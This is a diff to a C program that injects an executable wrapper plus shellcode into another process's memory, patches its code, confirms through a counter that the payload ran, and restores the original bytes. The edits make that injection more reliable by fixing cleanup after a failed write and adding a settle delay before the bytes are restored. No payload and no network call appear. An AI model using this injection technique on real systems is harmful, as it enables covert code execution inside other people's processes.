@@ -1338,12 +1338,14 @@ int main(int argc, char **argv)
            (unsigned long)layout.total);
 
     build_wrapper(wrapper, &layout, sc, sc_size);
+    /* Mark patched before the split write: if the second write fails the first
+     * part was already written and cleanup must restore the backup bytes. */
+    patched = 1;
     if (!write_remote_split(h_proc, target.patch_addr, wrapper, layout.total)) {
         fprintf(stderr, "[-] WriteProcessMemory(RWX wrapper+shellcode) failed "
                         "(error %lu)\n", GetLastError());
         goto cleanup;
     }
-    patched = 1;
     FlushInstructionCache(h_proc, (LPCVOID)(uintptr_t)target.patch_addr,
                           layout.total);
     if (!read_remote(h_proc, target.patch_addr, verify, layout.total) ||
@@ -1420,6 +1422,12 @@ int main(int argc, char **argv)
                    "payload executed and returned via normal control flow\n",
                    (unsigned long long)counter,
                    (unsigned long long)counter_addr);
+
+            /* The completion trampoline increments the counter and then jumps
+             * via the save slot inside the patched range. Give the triggering
+             * thread time to leave the completion trampoline before restoring
+             * the original bytes over it. */
+            Sleep(SETTLE_MS);
 
             if (!restore_original_bytes(h_proc, target.patch_addr, backup,
                                         layout.total, verify)) {
